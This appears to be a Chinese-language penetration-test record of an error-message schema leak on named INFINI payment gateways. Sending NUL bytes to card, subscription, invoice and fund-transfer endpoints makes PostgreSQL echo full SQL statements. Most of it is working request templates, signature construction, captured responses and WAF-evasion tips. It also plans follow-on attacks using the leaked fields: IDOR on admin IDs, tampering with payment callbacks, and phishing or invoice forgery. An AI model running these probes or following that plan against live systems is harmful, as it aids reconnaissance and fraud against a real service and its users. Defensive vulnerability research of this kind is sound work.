@@ -1,0 +1,385 @@
+# INFINI Go 业务网关 NUL 字节 → PostgreSQL 错误回显 schema 泄露
+
+## 结论一句话
+
+INFINI 系 Go 业务网关（openapi/gateway 与 dev 业务网关同源）把 query/body 参数值直接下推 PostgreSQL，但错误未在框架层包装（pq/pgx 驱动原始 error 直出），参数里塞 0x00（NUL）即可让 DB 抛错并 HTTP 200 完整回显服务端拼好的 `SELECT ... WHERE (...)`，泄露表名、列名、多租户过滤结构与软删除条件。**查询本身参数化（单引号无语法错），不是 SQL 注入。** 租户值取自当前凭证，query 参数无法覆盖。写路径（INSERT）同样未包装，可回吐完整列清单与 RETURNING 形状。
+
+## 已确认的入口
+
+| 入口 | 宿主 | 认证 | 泄露表 | 租户过滤 |
+|---|---|---|---|---|
+| `GET /v2/cards/list` | openapi.infini.money ≡ gateway.infini.money | Ed25519 v2 API Key（七段签名） | `ORGANIZATION_CARD` | `ENTITY_TYPE='ORGANIZATION' AND ENTITY_ID=<uuid>` |
+| `GET /v2/acquiring/subscription` | openapi.infini.money ≡ gateway.infini.money | Ed25519 v2 API Key（七段签名） | `subscription`（36 列） | `merchant_sub_id='<值>'`（需先持有任一商户 sub id） |
+| `GET /v2/acquiring/subscription/invoice/checkout` | openapi.infini.money | Ed25519 v2 API Key | `subscription_invoice`（17 列） | `invoice_no` + `subscription_id` + `merchant_id`（后两者取自凭证与本方订阅） |
+| `POST /v2/acquiring/subscription`（写路径） | openapi.infini.money | Ed25519 v2 API Key | `subscription` INSERT（25 列）+ `RETURNING "id"` | `merchant_id` 取自凭证 |
+| `POST /v2/funds/internal-transfer` | openapi.infini.money | Ed25519 v2 API Key（七段签名，scope 含 `fund.withdraw`） | `ORGANIZATION`（19 列） | `UID='<值>'` |
+| `GET /invoice/api/v1/customers/export`<br>`GET /invoice/api/v1/invoices/export` | gateway-dev.infini-labs.xyz | 业务 Cookie `access_token` | `customers` | 前者 `org_id`，后者 `user_id` |
+
+严重度：low（仅结构测绘，无数据越权、无注入）；价值在于为后续 IDOR/导出参数构造提供字段名与过滤语义。**subscription 表回显含 payer_email / next_invoice_at / cancel_reason 等计费字段名；subscription_invoice 回显含 payment_link / period_start / period_end / status / sent_at / due_at / paid_at / email_sent，是订阅收款与开票状态机的字段地图；ORGANIZATION 表回显含 ADMIN_USER_ID / SETTINGS / TAX_ID / REGISTRATION_NUMBER，是后台与资金方向最有用的字段地图。**
+
+---
+
+## A. 生产 v2 卡接口（Ed25519）
+
+### 前置条件
+
+1. 持有一个带 `card.create` / `card.reveal` scope 的 Ed25519 v2 API Key
+   - 获取路径：任一组织用 `type=20` 邮箱验证码自助创建（v2 API Key）
+   - 该 key 的 ip_whitelist 需覆盖出网 IP
+2. 按 INFINI-OPENAPI-V2 七段签名构造请求。**host 不入签名域**，所以同一套签名可在 openapi / gateway 两个宿主复用。
+
+### 请求模板
+
+```
+GET /v2/cards/list?status=%00 HTTP/1.1
+Host: openapi.infini.money
+Authorization: Ed25519 <sig>
+X-API-Key-ID: <key_id>
+X-API-Timestamp: <ts>
+X-API-Nonce: <nonce>
+Digest: <digest>
+```
+
+HTTP/2 下同样成立。
+
+### 实测回显
+
+#### 1) status=%00
+
+```
+HTTP/1.1 200
+{"code":52,
+ "message":"Failed to count cards: SELECT COUNT(1) FROM \"ORGANIZATION_CARD\" WHERE ((\"ENTITY_TYPE\"='ORGANIZATION' AND \"ENTITY_ID\"='c8e56db5-…') AND (\"STATUS\" IN ('\u0000'))): pq: invalid byte sequence for encoding \"UTF8\": 0x00",
+ "data":null}
+```
+
+复现中另一次观测同一请求返回 `{"code":500,"message":"<同上 SQL 片段>: pq: invalid byte sequence ..."}` —— **业务码在 52 / 500 之间不稳定，判据只看 message 里的 SQL 片段与 pq 报错**。
+
+泄露：表 `ORGANIZATION_CARD`、列 `ENTITY_TYPE` / `ENTITY_ID` / `STATUS`、租户隔离方式（`ENTITY_TYPE='ORGANIZATION' AND ENTITY_ID=<uuid>`）。
+
+#### 2) card_alias=%00
+
+回显片段含 `\"CARD_ALIAS\" LIKE '%\u0000%'` —— 泄露 `CARD_ALIAS` 列及模糊匹配写法。
+
+#### 3) status=active,%00
+
+`... AND (\"STATUS\" IN ('active','\u0000'))) ...` —— 数组参数同样是逐值下推。
+
+#### 4) 对照组
+
+- `status=active` → 200 `{"code":0,"data":{"cards":[],"total":0}}`
+- `status=' OR '1'='1` → 200 code0，无语法错
+- `card_alias=x'` → 200 code0
+
+单引号未造成语法错误 ⇒ 下推的是绑定参数，**参数化成立，排除 SQLi**。
+
+---
+
+## B. 生产 v2 订阅查询（Ed25519，finding#154）
+
+同一根因在 acquiring 模块的订阅查询上复现，**同一套 v2 签名、同一宿主组**，只是把入口换成 `/v2/acquiring/subscription`。
+
+### 前置条件
+
+任一自建/已持有的商户 v2 Ed25519 API Key（INFINI-OPENAPI-V2 七段签名），scope 覆盖 acquiring。签名头与 A 节完全一致。
+
+### 请求模板
+
+```
+GET /v2/acquiring/subscription?merchant_sub_id=%00 HTTP/2
+Host: openapi.infini.money
+X-API-Key-ID: <key_id>
+X-API-Timestamp: <ts>
+X-API-Nonce: <nonce>
+X-API-Digest: <sha256(body)>
+Authorization: Ed25519 <sig>
+```
+
+### 实测回显
+
+#### 1) 基线（真实 merchant_sub_id）
+
+```
+GET /v2/acquiring/subscription?merchant_sub_id=msubSUBTOK1793645559
+→ 200 {"code":0,"data":{...subscription 对象...}}
+```
+
+证明路由真实、签名鉴权通过。
+
+#### 2) merchant_sub_id=%00
+
+```
+HTTP/1.1 200
+{"code":52,
+ "message":"SELECT \"id\",\"merchant_id\",... FROM \"subscription\" WHERE \"merchant_sub_id\"='\u0000' LIMIT 1: pq: invalid byte sequence for encoding \"UTF8\": 0x00",
+ "data":null}
+```
+
+一次性回吐 `subscription` 表 **36 列**，含 `id` / `merchant_id` / `merchant_sub_id` / `payer_email` / `next_invoice_at` / `cancel_reason` 等。这一步的价值是拿到订阅计费表的完整字段清单与查询形状（`WHERE merchant_sub_id='…' LIMIT 1`），可直接用于后续：
+
+- 判断哪些字段属于商户侧可见、哪些属于平台侧（资金/计费语义）
+- 构造订阅 ID / 状态 / 分页参数的越权与遍历判据
+- 找同表其他读写端点做 IDOR
+
+#### 3) 对照组（判非注入 + 错误码语义）
+
+| 请求 | 响应 | 说明 |
+|---|---|---|
+| `merchant_sub_id=<正常值>` | 200 `{"code":0,...}` | 业务正常 |
+| `merchant_sub_id=<随机值>` | 200 `{"code":404,...}` | 查无记录，非 SQL 错 |
+| 缺 `merchant_sub_id` | 200 `{"code":51,...}` | 参数校验错误 |
+| `merchant_sub_id=%27`（单引号） | 200 `{"code":404,...}` | 无 SQL 语法错 ⇒ 参数化成立 |
+
+⇒ NUL 只是 schema oracle，不能升级为注入或跨租户读取。
+
+---
+
+## B2. 生产 v2 订阅发票 checkout（Ed25519，finding#161）
+
+同一根因延伸到订阅发票的读取。**`invoice_no` 本身可以是错的**——NUL 在 UTF8 校验阶段就抛错，早于任何匹配逻辑，所以只需要一条本方的 `subscription_id`。
+
+### 前置条件
+
+1. 任一商户 v2 Ed25519 API Key（同 A/B 节的七段签名与宿主）。
+2. 本方一条 `subscription_id`（UUID）。`invoice_no` 可为任意值。
+
+### 请求
+
+```
+GET /v2/acquiring/subscription/invoice/checkout?subscription_id=934727b9-2aaf-573c-8b3d-d83112ec1d59&invoice_no=%00 HTTP/2
+Host: openapi.infini.money
+X-API-Key-ID: <key_id>
+X-API-Timestamp: <ts>
+X-API-Nonce: <nonce>
+Digest: SHA-256=<b64(sha256(""))>
+Authorization: Ed25519 <sig>
+```
+
+签名域 = `INFINI-OPENAPI-V2\n<key_id>\nGET\n/v2/acquiring/subscription/invoice/checkout?subscription_id=...&invoice_no=%00\n<ts>\n<nonce>\nSHA-256=...\n`（query 按原文参与签名，host 不入域）。
+
+### 实测回显
+
+```
+HTTP 200
+{"code":52,
+ "message":"failed to query invoice: SELECT \"id\",\"invoice_no\",\"subscription_id\",\"merchant_id\",\"order_id\",\"period_start\",\"period_end\",\"amount\",\"currency\",\"status\",\"sent_at\",\"due_at\",\"paid_at\",\"payment_link\",\"created_at\",\"updated_at\",\"email_sent\" FROM \"subscription_invoice\" WHERE \"invoice_no\"='\u0000' AND \"subscription_id\"='934727b9-…' AND \"merchant_id\"='dae31837-…' LIMIT 1: pq: invalid byte sequence for encoding \"UTF8\": 0x00",
+ "data":null}
+```
+
+一次性回吐 `subscription_invoice` 表 **17 列**：
+
+- `payment_link` —— 收银台/付款链接字段（资金方向优先关注：链接由谁生成、能否被调用方间接影响）
+- `period_start` / `period_end` —— 计费周期，可用来构造重复开票、跨周期收款类测试
+- `status` / `sent_at` / `due_at` / `paid_at` / `email_sent` —— 发票状态机与投递状态（已发信 / 已逾期 / 已支付），是判断「哪张单该收钱、收到没」的字段依据
+- `amount` / `currency` / `order_id` / `merchant_id` / `subscription_id` / `invoice_no` —— 金额与实体关联键
+
+### 判据
+
+- message 前缀 `failed to query invoice:`
+- message 中同时出现 `FROM "subscription_invoice"` 与 `pq: invalid byte sequence for encoding "UTF8": 0x00`
+- WHERE 里三个条件同时出现：`invoice_no`（注入点） + `subscription_id` + `merchant_id`（后两者取自凭证，不可覆盖）
+
+### 失败排查
+
+| 现象 | 原因 |
+|---|---|
+| 业务码 + 无 SQL | `subscription_id` 不属于当前 key 的商户，租户条件在 SQL 前先拦掉；换成自己创建的订阅 |
+| code51 参数校验 | 缺 `subscription_id`（只给 invoice_no 不够） |
+| 401 | 签名域里 query 串必须与线上原文一致（`%00` 不要提前解码） |
+
+---
+
+## C. dev 网关 invoice 导出接口（Cookie）
+
+同一根因在 dev 业务网关的发票模块（`/invoice/api/v1/*`）复现。认证换成业务会话 Cookie，**不需要任何签名**。
+
+### 前置条件
+
+任一 dev 业务账号的 `Cookie: access_token=<dev 会话>`（域 `gateway-dev.infini-labs.xyz`）。
+
+### 请求与回显
+
+```
+GET /invoice/api/v1/customers/export?query=%00 HTTP/1.1
+Host: gateway-dev.infini-labs.xyz
+Cookie: access_token=<REDACTED>
+```
+
+```json
+HTTP/1.1 200
+{"code":500,"message":"SELECT COUNT(1) FROM \"customers\" WHERE ((\"org_id\"='cd34dcd9-…') AND (name LIKE '%\u0000%' OR email LIKE '%\u0000%')) AND \"deleted_at\"=0: pq: invalid byte sequence for encoding \"UTF8\": 0x00"}
+```
+
+另一路由（同 Cookie）泄漏出 `user_id` 租户过滤：
+
+```
+GET /invoice/api/v1/invoices/export?query=%00 HTTP/1.1
+Host: gateway-dev.infini-labs.xyz
+Cookie: access_token=<REDACTED>
+```
+
+```json
+HTTP/1.1 200
+{"code":500,"message":"SELECT \"name\",\"id\" FROM \"customers\" WHERE ((\"user_id\"='e34cf3c0-…' AND \"deleted_at\"=0) AND (\"name\" LIKE '%\u0000%')) AND \"deleted_at\"=0: pq: invalid byte sequence for encoding \"UTF8\": 0x00"}
+```
+
+`?ids=%00` 形态：
+
+```
+("id" IN('\u0000'))
+```
+
+### C 节新泄露点
+
+- 表 `customers`；列 `name` / `email` / `id` / `org_id` / `user_id` / `deleted_at`
+- 同一张表在两条路由上分别用 **org_id 过滤**（customers/export）与 **user_id 过滤**（invoices/export），说明租户模型是 org + user 双层；两值均取自当前会话，query/ids 无法覆盖 ⇒ 不能横向取他人数据
+- 软删除条件统一为 `"deleted_at"=0`
+- 导出接口用 CSV/xlsx，正常请求返回表头，可据此做基线对照
+
+### 对照（判「非注入」）
+
+```
+GET /invoice/api/v1/customers/export?query='
+→ HTTP 200，CSV 表头正常，无 pq 报错
+```
+
+⇒ 参数化查询成立，NUL 仅作 schema oracle。
+
+---
+
+## C2. 生产 v2 订阅创建（写路径，finding#161）
+
+这是本条目里唯一命中 **INSERT** 的入口：错误未包装同样发生在写路径，回显的不是 SELECT 而是完整 `INSERT INTO ... VALUES(...) RETURNING "id"`。
+
+### 前置条件
+
+同 B2（任一商户 v2 Ed25519 Key，scope 覆盖 acquiring）。需要能通过 `POST /v2/acquiring/subscription` 的业务参数校验。
+
+### 请求（NUL 放在 body 的字符串字段里）
+
+```
+POST /v2/acquiring/subscription HTTP/2
+Host: openapi.infini.money
+Content-Type: application/json
+X-API-Key-ID: <key_id>
+X-API-Timestamp: <ts>
+X-API-Nonce: <nonce>
+Digest: SHA-256=<b64(sha256(原始 body 字节))>
+Authorization: Ed25519 <sig>
+
+{"amount":"0.01","request_id":"<uuid>",
+ "subscription":{"merchant_sub_id":"msubI4299_nul1","plan_name":"plan\u0000x",
+   "amount":"2","interval_unit":"MONTH","interval_count":1,
+   "payer_email":"<邮箱>","invoice_lead_days":1,"invoice_due_days":1}}
+```
+
+两个注入点都通：`plan_name` 或 `merchant_sub_id` 里带 NUL 均可触发（NUL 只需出现在任意一个进入 INSERT 的字符串参数上，UTF8 编码校验先炸）。
+
+### 实测回显
+
+```
+HTTP 200
+{"code":52,
+ "message":"failed to create subscription: INSERT INTO \"subscription\"(\"subscription_id\",\"merchant_id\",...,\"failure_url\") VALUES(...) RETURNING \"id\": pq: invalid byte sequence for encoding \"UTF8\": 0x00",
+ "data":null}
+```
+
+### 泄露面与价值
+
+- **写路径 25 列完整清单**，比 SELECT 更有价值：能直接看出哪些字段由调用方提供（`plan_name` / `amount` / `interval_unit` / `interval_count` / `payer_email` / `invoice_lead_days` / `invoice_due_days` / `merchant_sub_id` / `request_id`）以及是否存在回调类字段（`success_url` / `failure_url`，与支付结果落地页相关）。后续测「改回调地址 / 改落地页 / 改收款链接」类资金问题时，先用这张列清单圈定可控字段。
+- **`RETURNING "id"`** —— 说明创建后主键由 DB 返回，响应体里的实体 id 即来自此。
+- **服务端默认值**：回显中可见 `user_language=en`、`status=pending`、`retry_interval=1` 一类未被调用方显式给出的列值为服务端填充，可用于判断哪些状态可由客户端绕过、哪些由后端锁定。
+- 材料另称 `subscription_id` 由服务端按 UUIDv5 生成（本条目按回显记录，未单独验证生成算法，复用时以实际 INSERT 片段为准）。
+
+### 注意
+
+- Digest 必须对**含 NUL 的原始 body 字节**求 sha256；JSON 转义写法（`\u0000`）与原始 0x00 字节两种都试一次，签名不一致会先掉在 401。
+- `request_id` 每次换新，否则幂等层可能先返回上次结果，看不到 pq 报错。
+- 同样属于 schema 泄露，不能升级为注入：参数是绑定值。
+
+---
+
+## D. 生产 v2 资金接口 internal-transfer（Ed25519，finding#160）
+
+同一根因落在**资金模块**上，而且参数在 **JSON body** 里而不是 query，泄露的是 `ORGANIZATION`（组织主表）。这是本靶标「找资金/后台漏洞」方向上信息价值最高的一处：拿到组织管理员 user id 与组织配置字段名。
+
+### 前置条件
+
+1. 任一组织用 `type=20` 邮箱验证码自助创建 v2 Ed25519 API Key；
+2. 该 key 的 `permissions` 含 `fund.withdraw`，`ip_whitelist` 为 `0.0.0.0/0`（或覆盖出口 IP）；
+3. 按 INFINI-OPENAPI-V2 七段签名：`INFINI-OPENAPI-V2\n<key_id>\nPOST\n/v2/funds/internal-transfer\n<ts>\n<nonce>\nSHA-256=<b64(sha256(body))>\n`，host 不入签名域。
+
+### 请求（已脱敏）
+
+```
+POST /v2/funds/internal-transfer HTTP/2
+Host: openapi.infini.money
+Content-Type: application/json
+X-API-Key-ID: <key>
+X-API-Timestamp: <ts>
+X-API-Nonce: <nonce>
+Digest: SHA-256=<b64(sha256(body))>
+Authorization: Ed25519 signature="<sig of 七段串>"
+
+{"recipient_uid":"\u0000","token_type":"USDT","amount":"1"}
+```
+
+### 实测回显
+
+```
+HTTP 200
+{"code":52,
+ "message":"SELECT \"ID\",\"USER_NAME\",\"BUSINESS_TYPE\",\"REGISTRATION_NUMBER\",\"TAX_ID\",\"COUNTRY\",\"ADDRESS\",\"PHONE\",\"EMAIL\",\"STATUS\",\"ADMIN_USER_ID\",\"SETTINGS\",\"CREATED_AT\",\"UPDATED_AT\",\"VERSION\",\"ORG_NAME\",\"UID\",\"LOGO\",\"CODE\" FROM \"ORGANIZATION\" WHERE \"UID\"='\u0000' LIMIT 1: pq: invalid byte sequence for encoding \"UTF8\": 0x00",
+ "data":null}
+```
+
+一次性回吐 `ORGANIZATION` 表 **19 列**。其中对后续攻击最有用的：
+
+- `ADMIN_USER_ID` —— 组织管理员用户 id，可直接喂给用户类/组织成员类 /v2 端点试 IDOR
+- `SETTINGS` —— 组织级配置（通常是 JSON，可能含开关、限额、回调地址）
+- `BUSINESS_TYPE` / `TAX_ID` / `REGISTRATION_NUMBER` / `COUNTRY` / `ADDRESS` / `PHONE` / `EMAIL` —— 组织实名与联系面（配合社工/钓鱼/发票伪造叙事）
+- `UID` / `CODE` / `ORG_NAME` —— 组织标识与展示名，可用于跨组织枚举判据
+- `VERSION` —— 说明是乐观锁更新，写端点通常带 `WHERE VERSION=x`，对并发/重放类测试有意义
+
+### 对照（关键）
+
+| 请求 | 响应 |
+|---|---|
+| `recipient_uid":"<合法 uid 3852929>` | 200 `{"code":102043,"message":"Account verification is not complete"}` —— 已过鉴权进业务层 |
+| `recipient_uid":"\u0000"` | 200 code52 完整 SELECT + pq 报错 |
+
+⇒ 同一字段两种输入一个走业务校验、一个出驱动错误，证明**参数确实进入 SQL 且错误未包装**，不是格式校验误报。
+
+### 注意
+
+- Digest 必须对**含 `\u0000` 的原始 body 字节**求 sha256，字符转义写法（`\u0000`）与原始字节两种都要试，签名不一致会先掉在 401。
+- `/v2/funds/*` 是一组同源实现（income / withdraw / records / internal-transfer），本参数形态可平移到同组其他端点。
+- 仍属 schema 泄露，不可升级为注入/读取：`amount`、`recipient_uid` 都是绑定参数。
+
+---
+
+## 判据
+
+- HTTP 200 且 message 中出现完整 `SELECT ... FROM "表名" WHERE (...)` 或 `INSERT INTO "表名"(...) VALUES(...) RETURNING ...` 片段
+- 同时出现 `pq: invalid byte sequence for encoding "UTF8": 0x00`
+- 业务码可能为 52 / 500 / 102043 等，不作为唯一判据
+
+## 失败排查
+
+| 现象 | 原因 |
+|---|---|
+| 401 / 403 / 302 | 签名段缺项、Digest 与 body 不一致、key 未生效或会话失效，先修凭证 |
+| 业务错误码（且 message 无 SQL） | key 缺对应 scope（card.* / acquiring / fund.withdraw）/ ip_whitelist 未覆盖出口；或会话无该模块权限 |
+| 200 但返回正常结果 / CSV | 网关前置 WAF 清洗了 `%00`，换 `card_alias`、`status[]`、`ids`、`merchant_sub_id`、`subscription_id`、`invoice_no`、`plan_name`、`recipient_uid` 或改走另一宿主 |
+| `internal error` 通用文案 | 该版本已加错误包装中间件，本手法失效 |
+
+## 后续可延伸
+
+拿到 WHERE / INSERT 结构后可据此构造「目标组织的卡/客户/订阅/发票/组织」类判据请求，配合 IDOR / 越权检查——但本环境已验证租户值（ENTITY_ID / org_id / user_id / merchant 归属 / subscription_id 归属）取自当前凭证，query/body 参数无法覆盖，横向需换凭证或找取实体来源的其他入口。
+
+`subscription` 的 36 列、`subscription_invoice` 的 17 列（尤其 `payment_link` / `period_start` / `period_end` / `paid_at`）与 `ORGANIZATION` 的 19 列（尤其 `ADMIN_USER_ID` / `SETTINGS`）是后续定位资金与后台读写的字段地图；订阅创建 INSERT 的 25 列则给出可写字段边界（含回调 URL 类字段），是「改收款/回调」方向的第一手线索。
+
+## 溯源
+
+- 原始报文：`i3114/nul_sweep.jsonl`、`i3221/logs/list_expand.jsonl`、`iCARDSEM/list_probe.jsonl`、`iCARDSEM/oracle.jsonl`、`iDEVINV2/sweep1.json`、`i4186/v2_log.jsonl`（finding#154 订阅查询）、`iDEVDOCS/route_probe.jsonl`（finding#160 资金入口）、`i4299/probe8.jsonl`、`i4299/probe9.jsonl`（finding#161 订阅发票 checkout 与订阅创建 INSERT）
+- 验证时间：2026-11-03
